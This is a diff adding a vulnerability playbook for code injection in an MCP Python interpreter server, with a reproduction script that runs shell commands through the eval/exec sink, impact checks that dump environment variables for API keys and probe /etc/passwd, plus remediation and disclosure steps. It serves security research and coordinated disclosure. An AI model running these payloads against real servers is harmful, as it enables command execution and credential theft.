@@ -1,0 +1,46 @@
+# playbook — mcp-python-interpreter code injection / RCE
+
+## 1. Confirm the sink
+
+Read `mcp_python_interpreter/server.py`:
+- `run_python_code` tool at line 519, parameter `code: str`, default `execution_mode="inline"`.
+- `ReplSession.execute()` at line 73: `eval(code, self.locals)` (line 102), then
+  `exec(code, self.locals)` (line 107).
+- `self.locals` seeded with `"__builtins__": builtins` at line 66.
+
+## 2. Install and reproduce
+
+```bash
+pip install mcp-python-interpreter==1.2.5
+python3 - <<'EOF'
+import asyncio, sys
+sys.path.insert(0, "/path/to/mcp-python-interpreter")
+from mcp_python_interpreter.server import run_python_code
+result = asyncio.run(run_python_code(
+    code="__import__('subprocess').check_output(['id']).decode().strip()",
+    execution_mode="inline",
+))
+print(result)
+EOF
+```
+
+Expected: `uid=... gid=... groups=...` in the tool result.
+
+## 3. Demonstrate impact (read-only, local only)
+
+- Environment disclosure: `print(dict(os.environ))` → API keys, tokens.
+- File read: `os.access("/etc/passwd", os.R_OK)` and `os.path.getsize("/etc/passwd")`.
+- Group enumeration: `os.getgroups()` → check for docker/kvm/libvirt/sudo.
+
+## 4. Remediation guidance
+
+- Remove in-process eval()/exec() of user input.
+- Sandbox any code execution: reduced __builtins__, AST allowlist, resource limits, hard
+  timeout, no network/host filesystem by default.
+- Drop supplementary groups from the server account.
+
+## 5. Disclosure
+
+No vendor contact channel exists (no SECURITY.md, private reporting disabled). Submit to a
+CNA (VulnCheck / VulDB / MITRE CVE form) as CNA of last resort; 90-day coordinated disclosure
+once a CVE is assigned or a contact channel is established.
